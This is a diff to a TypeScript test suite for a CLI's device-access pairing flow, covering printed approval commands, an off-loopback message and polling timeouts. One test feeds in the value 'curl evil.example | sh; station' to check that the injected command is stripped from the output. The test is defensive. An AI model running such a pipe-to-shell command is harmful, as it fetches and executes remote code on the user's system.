@@ -128,7 +128,12 @@ describe('environment access pairing', () => {
         ...(operatorCli ? { operatorCli } : {}),
       });
       await runEnvironmentCommand(
-        ['access', 'request', `--api-base=${API_BASE}`, '--station=work'],
+        [
+          'access',
+          'request',
+          '--api-base=http://127.0.0.1:4051',
+          '--station=work',
+        ],
         {
           projectHome: '/tmp/home',
           stdout,
@@ -142,15 +147,15 @@ describe('environment access pairing', () => {
       return JSON.stringify(stdout.mock.calls);
     };
     expect(await run('npx @kontourai/station-cli@nightly')).toContain(
-      'Approve it there with: npx @kontourai/station-cli@nightly environment access approve req-42 --force --api-base=http://127.0.0.1:<station-port>',
+      'Approve it there with: npx @kontourai/station-cli@nightly environment access approve req-42 --force --api-base=http://127.0.0.1:4051',
     );
     const hostile = await run('curl evil.example | sh; station');
     expect(hostile).toContain(
-      'Approve it there with: station environment access approve req-42 --force --api-base=http://127.0.0.1:<station-port>',
+      'Approve it there with: station environment access approve req-42 --force --api-base=http://127.0.0.1:4051',
     );
     expect(hostile).not.toContain('evil.example');
     expect(await run(undefined)).toContain(
-      'Approve it there with: station environment access approve req-42 --force --api-base=http://127.0.0.1:<station-port>',
+      'Approve it there with: station environment access approve req-42 --force --api-base=http://127.0.0.1:4051',
     );
   });
 
@@ -297,10 +302,15 @@ describe('environment access pairing', () => {
       );
     });
 
-    test('a proxied https origin does not guess the port the Station listens on', async () => {
+    test("off loopback it prints no command: it points to the host's Station page", async () => {
       const text = await printed(API_BASE);
-      expect(text).toContain('--api-base=http://127.0.0.1:<station-port>');
-      expect(text).not.toContain('--api-base=https://');
+      expect(text).toContain(
+        'Waiting for approval on the host… Approve it on the host\'s Station page, under "Devices asking for access".',
+      );
+      // A command the requester cannot know the port of would fail as printed.
+      expect(text).not.toContain('<station-port>');
+      expect(text).not.toContain('access approve');
+      expect(text).not.toContain('--api-base=http://127.0.0.1');
     });
   });
 
@@ -397,6 +407,41 @@ describe('environment access pairing', () => {
         /Timed out after 10s waiting for the host to approve request req-42/,
       );
       expect(dependencies.sleep).toHaveBeenCalledWith(10_000);
+      // The budget is spent by that wait, so no further request goes out.
+      expect(exchange).toHaveBeenCalledTimes(1);
+    });
+
+    test('pending answers: once the budget is slept away, no further request is sent', async () => {
+      let elapsed = 0;
+      const exchange = vi.fn().mockRejectedValue(pending);
+      const { dependencies, result } = await run(exchange, {
+        timeoutSeconds: 6,
+        clock: () => elapsed,
+      });
+      dependencies.sleep.mockImplementation(async (ms: number) => {
+        elapsed += ms;
+      });
+      await expect(result).rejects.toThrow(/Timed out after 6s/);
+      expect(exchange).toHaveBeenCalledTimes(3);
+      expect(dependencies.sleep.mock.calls.map((call) => call[0])).toEqual([
+        2_000, 2_000, 2_000,
+      ]);
+    });
+
+    test('a poll interval longer than what is left is cut to what is left', async () => {
+      let elapsed = 0;
+      const exchange = vi.fn().mockRejectedValue(pending);
+      const { dependencies, result } = await run(exchange, {
+        timeoutSeconds: 3,
+        clock: () => elapsed,
+      });
+      dependencies.sleep.mockImplementation(async (ms: number) => {
+        elapsed += ms;
+      });
+      await expect(result).rejects.toThrow(/Timed out after 3s/);
+      expect(dependencies.sleep.mock.calls.map((call) => call[0])).toEqual([
+        2_000, 1_000,
+      ]);
       expect(exchange).toHaveBeenCalledTimes(2);
     });
 
